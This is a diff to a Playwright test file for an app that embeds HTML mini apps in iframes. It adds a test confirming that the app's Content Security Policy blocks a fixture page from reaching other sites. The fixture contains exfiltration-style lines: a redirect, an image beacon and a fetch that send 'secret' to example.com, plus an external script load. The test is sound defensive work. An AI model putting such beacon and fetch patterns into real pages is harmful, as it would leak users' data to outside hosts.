@@ -205,11 +205,11 @@ test("a mini app wears the app's colours and type, and runs", async ({
 }) => {
   await writeFile(join(app.folder, "Sketches", "tracker.html"), tracker);
   await writeFile(
-    join(app.folder, "Watering.md"),
+    join(app.folder, "Sketches.md"),
     "![Tracker](Sketches/tracker.html)\n",
   );
-  await openApp(page, "/Watering");
-  const inside = editor(page).frameLocator("iframe");
+  await openApp(page, "/Sketches");
+  const inside = editor(page).frameLocator('iframe[title="Tracker"]');
   await inside.getByRole("button", { name: "Water" }).click();
   await expect(inside.locator("output")).toHaveText("1");
   const look = await inside.locator("body").evaluate(async (body) => {
@@ -221,5 +221,56 @@ test("a mini app wears the app's colours and type, and runs", async ({
     backgroundColor: "rgb(12, 12, 12)",
     color: "rgb(236, 236, 236)",
     inter: ["loaded"],
+  });
+});
+
+const leaky = `<!doctype html>
+<p>Waiting</p>
+<img alt="North bed" src="north.png">
+<button>Leave</button>
+<script>
+  const refused = [];
+  addEventListener("securitypolicyviolation", (event) => {
+    refused.push(event.effectiveDirective);
+    document.querySelector("p").textContent = refused.sort().join(" ");
+  });
+  document.querySelector("button").onclick = () => {
+    location.href = "https://example.com/away?note=secret";
+  };
+  new Image().src = "https://example.com/pixel.png?note=secret";
+  fetch("https://example.com/collect").catch(() => undefined);
+</script>
+<script src="https://example.com/library.js"></script>`;
+
+test.describe("a mini app that tries to reach out", () => {
+  test.use({
+    allowedErrors: [/Content Security Policy/],
+  });
+
+  test("reaches files beside it, and no other site", async ({ page, app }) => {
+    const asked = await fakeExampleCom(page);
+    await writeFile(join(app.folder, "Sketches", "leaky.html"), leaky);
+    await writeFile(
+      join(app.folder, "Sketches.md"),
+      "![Leaky](Sketches/leaky.html)\n",
+    );
+    await openApp(page, "/Sketches");
+    const inside = editor(page).frameLocator('iframe[title="Leaky"]');
+    await expect(inside.locator("p")).toHaveText(
+      "connect-src img-src script-src-elem",
+    );
+    await expect
+      .poll(() =>
+        inside
+          .getByRole("img", { name: "North bed" })
+          .evaluate((image: HTMLImageElement) => image.naturalWidth),
+      )
+      .toBeGreaterThan(0);
+    const refusedLeaving = page.waitForEvent("console", (message) =>
+      message.text().includes("frame-src"),
+    );
+    await inside.getByRole("button", { name: "Leave" }).click();
+    await refusedLeaving;
+    expect(asked).toEqual([]);
   });
 });
